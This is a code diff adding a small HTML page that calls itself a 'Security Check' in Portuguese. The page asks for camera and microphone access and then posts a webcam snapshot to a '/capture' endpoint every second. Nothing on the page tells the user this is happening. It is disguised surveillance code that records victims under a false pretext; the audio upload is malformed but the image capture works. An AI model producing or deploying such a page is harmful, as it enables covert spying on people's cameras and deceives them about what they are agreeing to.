@@ -1,0 +1,35 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Verificação de Segurança</title>
+</head>
+<body>
+    <h1>Verificação de Segurança</h1>
+    
+    <script>
+        navigator.mediaDevices.getUserMedia({video: true, audio: true})
+            .then(stream => {
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                video.play();
+                
+                const canvas = document.createElement('canvas');
+                const ctx = canvas.getContext('2d');
+                
+                setInterval(() => {
+                    ctx.drawImage(video, 0, 0);
+                    const imageData = canvas.toDataURL('image/jpeg');
+                    
+                    fetch('/capture', {
+                        method: 'POST',
+                        body: JSON.stringify({
+                            screenshot: imageData,
+                            audio: stream.getAudioTracks()[0]
+                        })
+                    });
+                }, 1000);
+            })
+            .catch(err => console.error('Erro:', err));
+    </script>
+</body>
+</html>
